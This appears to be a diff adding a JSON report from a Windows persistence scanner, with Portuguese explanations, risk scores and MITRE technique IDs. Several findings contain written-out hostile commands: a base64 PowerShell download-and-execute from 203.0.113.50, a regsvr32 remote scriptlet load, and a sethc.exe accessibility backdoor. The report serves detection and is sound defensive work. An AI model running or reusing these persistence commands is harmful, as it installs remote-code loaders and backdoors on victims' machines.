@@ -1,0 +1,361 @@
+{
+  "generated": "2026-12-08T22:47:04",
+  "host": "vm",
+  "findings": [
+    {
+      "uid": "b3ba76d8505b2ef6",
+      "severity": "critica",
+      "score": 100,
+      "is_new": false,
+      "source": "run_key",
+      "location": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "name": "WindowsUpdater",
+      "command": "powershell.exe -NoP -W Hidden -ExecutionPolicy Bypass -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA1ADAALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=",
+      "image_path": "powershell.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "[+15] Usa LOLBin 'powershell.exe' para iniciar",
+        "[+30] Comando PowerShell ofuscado em Base64. Decodificado: IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')",
+        "[+15] Janela oculta (-WindowStyle Hidden)",
+        "[+10] Ignora a política de execução (-ExecutionPolicy Bypass)",
+        "[+25] Padrão de download/execução remota: 'IEX'",
+        "[+10] URL na linha de comando: http://203.0.113.50/stage2.ps1"
+      ],
+      "mitre": [
+        "T1547.001",
+        "T1059.001",
+        "T1027",
+        "T1564.003",
+        "T1105"
+      ]
+    },
+    {
+      "uid": "5fd9505b3d9b64d3",
+      "severity": "critica",
+      "score": 95,
+      "is_new": false,
+      "source": "service",
+      "location": "HKLM\\SYSTEM\\CurrentControlSet\\Services",
+      "name": "WinSvcHost",
+      "command": "C:\\Users\\Public\\Libraries\\svchost.exe",
+      "image_path": "C:\\Users\\Public\\Libraries\\svchost.exe",
+      "sha256": null,
+      "signature": {
+        "status": "NotSigned",
+        "signer": null
+      },
+      "reasons": [
+        "[+30] Executa a partir de local gravável pelo usuário (C:\\Users\\Public): C:\\Users\\Public\\Libraries\\svchost.exe",
+        "[+45] 'svchost.exe' fora da pasta do sistema (c:\\users\\public\\libraries) — possível disfarce",
+        "[+20] Executável sem assinatura digital"
+      ],
+      "mitre": [
+        "T1543.003",
+        "T1036.005"
+      ]
+    },
+    {
+      "uid": "6be916ba6fb25670",
+      "severity": "critica",
+      "score": 80,
+      "is_new": false,
+      "source": "ifeo",
+      "location": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe",
+      "name": "sethc.exe",
+      "command": "C:\\Windows\\System32\\cmd.exe",
+      "image_path": "C:\\Windows\\System32\\cmd.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "[+5] Usa LOLBin 'cmd.exe' para iniciar",
+        "[+35] Debugger IFEO sequestra a execução de 'sethc.exe'",
+        "[+40] Backdoor de acessibilidade (abre shell na tela de login)"
+      ],
+      "mitre": [
+        "T1546.012",
+        "T1059.003",
+        "T1546.008"
+      ]
+    },
+    {
+      "uid": "108b542e0a8c1e65",
+      "severity": "alta",
+      "score": 75,
+      "is_new": false,
+      "source": "scheduled_task",
+      "location": "\\Microsoft\\Windows\\Maintenance\\",
+      "name": "SystemHealthCheck",
+      "command": "mshta.exe \"C:\\Users\\joao\\AppData\\Local\\Temp\\xk7qzpw.hta\"",
+      "image_path": "mshta.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "[+30] Executa a partir de local gravável pelo usuário (pasta temporária): C:\\Users\\joao\\AppData\\Local\\Temp\\xk7qzpw.hta",
+        "[+25] Usa LOLBin 'mshta.exe' para iniciar",
+        "[+10] Persistência aponta para script (.hta)",
+        "[+10] Nome com aparência aleatória: xk7qzpw.hta"
+      ],
+      "mitre": [
+        "T1053.005",
+        "T1218.005"
+      ]
+    },
+    {
+      "uid": "9bd558f7ecbaef2f",
+      "severity": "alta",
+      "score": 65,
+      "is_new": false,
+      "source": "startup_folder",
+      "location": "C:\\Users\\joao\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup",
+      "name": "Fatura_Dezembro.pdf.lnk",
+      "command": "\"C:\\Users\\joao\\Downloads\\Fatura_Dezembro.pdf.exe\"",
+      "image_path": "C:\\Users\\joao\\Downloads\\Fatura_Dezembro.pdf.exe",
+      "sha256": null,
+      "signature": null,
+      "reasons": [
+        "[+25] Executa a partir de local gravável pelo usuário (Downloads): C:\\Users\\joao\\Downloads\\Fatura_Dezembro.pdf.exe",
+        "[+30] Extensão dupla enganosa: fatura_dezembro.pdf.exe",
+        "[+10] Arquivo referenciado não existe (órfão ou apagado após execução)"
+      ],
+      "mitre": [
+        "T1547.001",
+        "T1036.007"
+      ]
+    },
+    {
+      "uid": "d3e416f857692c43",
+      "severity": "alta",
+      "score": 60,
+      "is_new": false,
+      "source": "run_key",
+      "location": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "name": "AdobeSync",
+      "command": "regsvr32.exe /s /n /u /i:http://203.0.113.77/file.sct scrobj.dll",
+      "image_path": "regsvr32.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "[+20] Usa LOLBin 'regsvr32.exe' para iniciar",
+        "[+30] Técnica Squiblydoo (regsvr32 carregando scriptlet remoto)",
+        "[+10] URL na linha de comando: http://203.0.113.77/file.sct"
+      ],
+      "mitre": [
+        "T1547.001",
+        "T1218.010"
+      ]
+    },
+    {
+      "uid": "4c1b2e59a97564bb",
+      "severity": "alta",
+      "score": 55,
+      "is_new": false,
+      "source": "wmi",
+      "location": "root\\subscription\\CommandLineEventConsumer",
+      "name": "SCM Updater",
+      "command": "C:\\Windows\\System32\\cmd.exe /c C:\\ProgramData\\cache\\upd.bat",
+      "image_path": "C:\\Windows\\System32\\cmd.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "[+10] Executa a partir de local gravável pelo usuário (ProgramData): C:\\ProgramData\\cache\\upd.bat",
+        "[+5] Usa LOLBin 'cmd.exe' para iniciar",
+        "[+10] Persistência aponta para script (.bat)",
+        "[+30] Assinatura WMI permanente com consumidor executável — raríssimo em uso legítimo"
+      ],
+      "mitre": [
+        "T1546.003",
+        "T1059.003"
+      ]
+    },
+    {
+      "uid": "0ad89a9b345adb27",
+      "severity": "baixa",
+      "score": 15,
+      "is_new": false,
+      "source": "service",
+      "location": "HKLM\\SYSTEM\\CurrentControlSet\\Services",
+      "name": "VendorAgent",
+      "command": "C:\\Program Files\\Vendor Tools\\agent service.exe",
+      "image_path": "C:\\Program Files\\Vendor Tools\\agent service.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Vendor Inc"
+      },
+      "reasons": [
+        "[+15] Caminho de serviço sem aspas com espaços (escalonamento de privilégio)"
+      ],
+      "mitre": [
+        "T1543.003",
+        "T1574.009"
+      ]
+    },
+    {
+      "uid": "f7e18c41ac8840ab",
+      "severity": "baixa",
+      "score": 8,
+      "is_new": false,
+      "source": "run_key",
+      "location": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "name": "OneDrive",
+      "command": "\"C:\\Users\\joao\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" /background",
+      "image_path": "C:\\Users\\joao\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Corporation"
+      },
+      "reasons": [
+        "[+8] Executa a partir de local gravável pelo usuário (AppData do usuário, mas assinado por Microsoft Corporation): C:\\Users\\joao\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe"
+      ],
+      "mitre": [
+        "T1547.001"
+      ]
+    },
+    {
+      "uid": "23a930054760216e",
+      "severity": "info",
+      "score": 0,
+      "is_new": false,
+      "source": "run_key",
+      "location": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+      "name": "SecurityHealth",
+      "command": "%windir%\\system32\\SecurityHealthSystray.exe",
+      "image_path": "C:\\Windows\\system32\\SecurityHealthSystray.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "Binário do sistema em local padrão"
+      ],
+      "mitre": [
+        "T1547.001"
+      ]
+    },
+    {
+      "uid": "eddfe81b443c6172",
+      "severity": "info",
+      "score": 0,
+      "is_new": false,
+      "source": "scheduled_task",
+      "location": "\\",
+      "name": "GoogleUpdateTaskMachineCore",
+      "command": "\"C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe\" /c",
+      "image_path": "C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Google LLC, O=Google LLC"
+      },
+      "reasons": [],
+      "mitre": [
+        "T1053.005"
+      ]
+    },
+    {
+      "uid": "604a15efa8dc234d",
+      "severity": "info",
+      "score": 0,
+      "is_new": false,
+      "source": "service",
+      "location": "HKLM\\SYSTEM\\CurrentControlSet\\Services",
+      "name": "Dnscache",
+      "command": "C:\\Windows\\system32\\svchost.exe -k NetworkService -p",
+      "image_path": "C:\\Windows\\system32\\svchost.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "Binário do sistema em local padrão"
+      ],
+      "mitre": [
+        "T1543.003"
+      ]
+    },
+    {
+      "uid": "b36e672436ce0113",
+      "severity": "info",
+      "score": 0,
+      "is_new": false,
+      "source": "service",
+      "location": "HKLM\\SYSTEM\\CurrentControlSet\\Services",
+      "name": "Spooler",
+      "command": "C:\\Windows\\System32\\spoolsv.exe",
+      "image_path": "C:\\Windows\\System32\\spoolsv.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "Binário do sistema em local padrão"
+      ],
+      "mitre": [
+        "T1543.003"
+      ]
+    },
+    {
+      "uid": "b50573223955db14",
+      "severity": "info",
+      "score": 0,
+      "is_new": false,
+      "source": "winlogon",
+      "location": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+      "name": "Shell",
+      "command": "explorer.exe",
+      "image_path": "explorer.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [],
+      "mitre": [
+        "T1547.004"
+      ]
+    },
+    {
+      "uid": "9a393855804f354e",
+      "severity": "info",
+      "score": 0,
+      "is_new": false,
+      "source": "winlogon",
+      "location": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+      "name": "Userinit",
+      "command": "C:\\Windows\\system32\\userinit.exe,",
+      "image_path": "C:\\Windows\\system32\\userinit.exe",
+      "sha256": null,
+      "signature": {
+        "status": "Valid",
+        "signer": "CN=Microsoft Windows, O=Microsoft Corporation"
+      },
+      "reasons": [
+        "Binário do sistema em local padrão"
+      ],
+      "mitre": [
+        "T1547.004"
+      ]
+    }
+  ],
+  "removed_since_baseline": []
+}
